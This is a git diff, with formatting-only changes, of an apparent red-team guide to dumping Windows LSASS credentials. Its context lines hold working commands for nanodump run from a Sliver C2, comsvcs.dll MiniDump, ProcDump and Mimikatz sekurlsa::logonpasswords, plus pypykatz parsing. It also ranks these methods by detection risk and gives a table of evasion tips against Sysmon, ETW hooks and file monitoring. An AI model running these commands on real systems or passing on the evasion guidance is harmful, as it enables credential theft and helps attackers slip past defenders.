@@ -3,7 +3,7 @@
 ## Method Comparison
 
 | Method | Disk Touch | Detection Risk | Requires Admin | Notes |
-|--------|-----------|----------------|---------------|-------|
+| -------- | ----------- | ---------------- | --------------- | ------- |
 | Mimikatz sekurlsa::logonpasswords | No (in-memory) | HIGH (known signature) | Yes | Classic, heavily signatured |
 | nanodump | No (direct syscalls) | LOW | Yes | Syscall-based, small footprint |
 | comsvcs.dll MiniDump | Yes (dump file) | MEDIUM | Yes | LOLBAS, built-in Windows |
@@ -17,6 +17,7 @@
 ### Tier 1: Lowest Detection (Recommended)
 
 #### nanodump (Direct Syscalls)
+
 ```bash
 # From Sliver/C2
 execute-assembly nanodump.exe --write C:\temp\debug.dmp
@@ -29,6 +30,7 @@ pypykatz lsa minidump debug.dmp
 ```
 
 #### comsvcs.dll (LOLBAS)
+
 ```powershell
 # Find LSASS PID
 tasklist /fi "imagename eq lsass.exe"
@@ -40,6 +42,7 @@ rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump <LSASS_PID> C:\temp\debug
 ### Tier 2: Moderate Detection
 
 #### ProcDump (Signed Microsoft Binary)
+
 ```bash
 # Direct dump
 procdump.exe -accepteula -ma lsass.exe C:\temp\debug.dmp
@@ -49,6 +52,7 @@ procdump.exe -accepteula -r -ma lsass.exe C:\temp\debug.dmp
 ```
 
 #### Mimikatz (In-Memory)
+
 ```
 # From interactive session
 privilege::debug
@@ -118,7 +122,7 @@ pypykatz lsa minidump debug.dmp -o grep > creds.grep
 ## Detection Indicators
 
 | Indicator | Detection Source | OPSEC Mitigation |
-|-----------|-----------------|------------------|
+| ----------- | ----------------- | ------------------ |
 | Access to lsass.exe process | Sysmon Event 10 | Use cloned handles, indirect access |
 | MiniDumpWriteDump API | ETW/API hooks | Direct syscalls (nanodump) |
 | Credential dump files on disk | File monitoring | In-memory only, pipe to C2 |
